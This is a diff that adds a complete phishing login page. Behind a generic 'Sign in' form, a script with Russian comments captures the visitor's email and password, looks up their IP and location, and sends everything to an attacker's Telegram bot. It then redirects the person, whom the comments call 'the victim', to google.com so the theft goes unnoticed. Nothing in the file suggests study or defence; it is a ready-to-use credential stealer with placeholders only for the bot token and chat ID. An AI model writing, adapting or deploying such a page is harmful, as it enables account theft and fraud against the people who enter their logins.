@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sign in</title>
+    <style>
+        body { font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif; background: #f4f4f5; display: flex; align-items: center; justify-content: center; min-height: 100vh; margin: 0; }
+        .card { background: #fff; padding: 40px; border-radius: 12px; width: 360px; box-shadow: 0 4px 24px #0001; }
+        h1 { font-size: 22px; margin: 0 0 8px; color: #111; }
+        p { color: #666; font-size: 14px; margin: 0 0 24px; }
+        label { display: block; font-size: 13px; color: #333; margin-bottom: 6px; }
+        input { width: 100%; padding: 11px; margin-bottom: 16px; border: 1px solid #d4d4d8; border-radius: 8px; font-size: 14px; box-sizing: border-box; }
+        input:focus { outline: none; border-color: #3b82f6; box-shadow: 0 0 0 3px #3b82f61a; }
+        button { width: 100%; padding: 12px; background: #3b82f6; color: #fff; border: 0; border-radius: 8px; font-size: 15px; font-weight: 600; cursor: pointer; }
+        button:hover { background: #2563eb; }
+    </style>
+</head>
+<body>
+    <form class="card" id="loginForm">
+        <h1>Sign in</h1>
+        <p>to continue to the service</p>
+        <label>Email</label>
+        <input type="email" name="email" placeholder="you@example.com" required>
+        <label>Password</label>
+        <input type="password" name="password" placeholder="Your password" required>
+        <button type="submit">Sign in</button>
+    </form>
+
+    <script>
+        // === НАСТРОЙКИ ===
+        const TG_TOKEN = 'ТУТ_ТОКЕН_БОТА';
+        const TG_CHAT_ID = 'ТУТ_ТВОЙ_ID';
+        const TARGET_URL = 'https://google.com'; // Куда перекинуть после ввода
+
+        document.getElementById('loginForm').addEventListener('submit', async function(e) {
+            e.preventDefault(); // Стопим отправку формы
+
+            const formData = new FormData(this);
+            const email = formData.get('email');
+            const password = formData.get('password');
+            let ip = 'Скрыт';
+            let geo = '';
+
+            // 1. Пытаемся получить IP и гео через бесплатный API
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                ip = data.ip;
+                geo = `${data.country_name}, ${data.city}, ${data.org}`;
+            } catch (err) {
+                console.log('Гео не определилось');
+            }
+
+            const ua = navigator.userAgent;
+            const message = `🔐 Новые данные!\n\n📧 Логин: ${email}\n🔑 Пароль: ${password}\n\n🌍 IP: ${ip}\n📍 Гео: ${geo}\n💻 UA: ${ua}`;
+
+            // 2. Отправляем прямо в Телеграм
+            try {
+                await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: TG_CHAT_ID,
+                        text: message
+                    })
+                });
+            } catch (err) {
+                console.error('Ошибка отправки в ТГ', err);
+            }
+
+            // 3. Перекидываем жертву на настоящий сайт
+            window.location.href = TARGET_URL;
+        });
+    </script>
+</body>
+</html>
